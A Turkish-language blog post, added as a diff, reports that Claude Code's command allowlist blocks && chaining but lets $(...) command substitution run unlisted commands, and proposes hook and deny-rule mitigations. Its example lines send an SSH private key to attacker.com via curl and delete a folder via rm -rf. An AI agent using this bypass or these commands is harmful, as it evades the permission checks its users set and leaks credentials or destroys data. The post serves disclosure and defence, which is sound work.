@@ -1,0 +1,97 @@
+---
+title: "Claude Code Allowlist'indeki Kör Nokta"
+description: "Claude Code'un izin sistemi && ile komut zincirlemeyi engelliyor ama command substitution (komut ikamesi) olduğu gibi geçiyor. Test edip bulduklarım."
+date: 2026-02-17
+slug: "claude-code-allowlistindeki-kor-nokta"
+tags: ["claude-code", "güvenlik", "ai-araçları"]
+lang: "tr"
+social_post: |
+  Claude Code'un allowlist'i && ile komut zincirlemeyi engelliyor ama $(...) komut ikamesi olduğu gibi geçiyor.
+
+  ls $(whoami) çalıştırınca whoami izinsiz çalışıyor. Allowlist'i kesin güvenlik sınırı gibi görmemek lazım.
+---
+
+Bir süredir Claude Code'un ajan olarak hangi komutları çalıştırabileceğini kısıtlamak için permission allowlist (izin listesi) özelliğini kullanıyorum. Klasik kurulum: sadece `ls`, `cat` ve kendi yazdığım birkaç özel araca izin ver, geri kalan her şey bloklansın.
+
+Ama işler tam da öyle yürümüyor. Bir yandan da kısmen bile olsa güvenli bir şekilde YOLO modunda takılmak istiyorum, dolayısıyla bu sınırların gerçekten çalışması önemli.
+
+## Ne Buldum?
+
+Claude Code, `&&` ile komut zincirlemeyi düzgün şekilde engelliyor. Örneğin `ls` komutuna izin verdiyseniz, ajanın `ls && rm -rf /` çalıştırmasına müsaade etmiyor. Güzel, zaten dokümantasyon da bunu açıkça söylüyor.
+
+Fakat `$(...)` ile yapılan command substitution (komut ikamesi) bu kontrolden resmen elini kolunu sallayarak geçiyor.
+
+Hemen test ettim:
+
+```bash
+ls $(echo "test")
+# Result: "no such file or directory: test"
+```
+
+Dur bir dakika. `ls` izin listesinde var ama `echo` yok. Buna rağmen `echo` çalıştı çünkü `$(...)` içindeydi. Shell önce parantezin içindeki komutu değerlendiriyor, sonra çıktısını dışarıdaki komuta argüman olarak veriyor.
+
+Aynı şeyi `whoami` ile denedim:
+
+```bash
+ls $(whoami)
+# Result: "no such file or directory: fatih"
+```
+
+Çıktıda kendi kullanıcı adım göründü. Yani `whoami` izin listemde olmamasına rağmen çatır çatır çalıştı.
+
+Peki bunun içinde `whoami` yerine `rm -rf` olsaydı ne olacaktı?
+
+Claude Code'u bir allowlist ile çalıştırıyorsanız muhtemelen bunu gerçek bir güvenlik sınırı olarak görüyorsunuz. "Sadece `ls`, `cat` ve kendi araçlarıma izin verdim, başka hiçbir şey çalışamaz" diyorsunuz.
+
+Halbuki izin verdiğiniz herhangi bir komut, başka herhangi bir komutu çalıştırmak için taşıyıcıya dönüşebiliyor:
+
+```bash
+# curl izin listesindeyse SSH anahtarınızı dışarı sızdırabilir
+curl $(cat ~/.ssh/id_rsa | base64)@attacker.com
+
+# ls izin listesindeyse önce klasörünüzü siler
+ls $(rm -rf important_folder)
+```
+
+İçteki komut, dıştaki komut daha devreye girmeden çalışıp bitiyor. Dıştaki komut ne olduğunu görene kadar iş işten geçmiş oluyor.
+
+## Neler Engelleniyor, Neler Geçiyor?
+
+| Desen                 | Engelleniyor mu? |
+| --------------------- | ---------------- |
+| `&&` zincirleme       | Evet             |
+| `\|\|` zincirleme     | Evet             |
+| `;` ayırıcı           | Evet             |
+| `$(...)` ikamesi      | Hayır            |
+| Backtick (`` `...` ``)| Muhtemelen hayır |
+
+## Çözüm Olarak Hook Ekleyebilirsiniz
+
+İlk seçenek, komut çalışmadan önce devreye giren ve substitution desenlerini tarayan bir pre-tool hook yazmak:
+
+```javascript
+const dangerous = /\$\(|\`/;
+if (dangerous.test(command)) {
+  process.exit(1);
+}
+```
+
+Ya da konfigürasyona doğrudan `deny` kuralları eklemeyi deneyebilirsiniz:
+
+```json
+{
+  "deny": ["Bash(*$(*)*)", "Bash(*`*`*)"]
+}
+```
+
+Açıkçası glob eşleştirmenin bu desenleri kesin olarak yakalayıp yakalamadığını test etmedim. Yakalamıyor da olabilir.
+
+## Benim Yorumum
+
+Bana kalırsa asıl çözüm, allowlist'leri kesin bir güvenlik sınırı gibi görmemek. Shell tarafında komutları birbirine bağlamanın çok fazla yolu var. Subshell'ler, process substitution, backtick'ler ve kim bilir daha neler.
+
+Allowlist'leri kolaylık için kullanın. Sık çalıştırılan komutlarda sürekli onay ekranıyla uğraşmamak için baya iş görüyorlar. Ama kararlı bir ajanın keyfi kod çalıştırmasını durduracağını varsaymayın. Claude bir şeyi gerçekten çalıştırmak isterse muhtemelen bir yolunu bulur.
+
+Anthropic bunu bir bug olarak mı görüyor yoksa beklenen davranış mı sayıyor bilmiyorum. Belki benim gözden kaçırdığım bir yerde dokümante edilmiştir. Ama güvenlik modelinizi "sadece bu komutlar çalışabilir" varsayımı üzerine kuruyorsanız bu boşluktan mutlaka haberiniz olmalı.
+
+Daha sıkı bir komut filtreleme katmanı arıyorsanız [claude-code-safety-net](https://github.com/kenryu42/claude-code-safety-net) eklentisine göz atabilirsiniz. Ekstra doğrulama katmanları ekleyen bir proje. Tam olarak bu açığı yakalayıp yakalamadığını henüz test etmedim ama bakmaya değer.
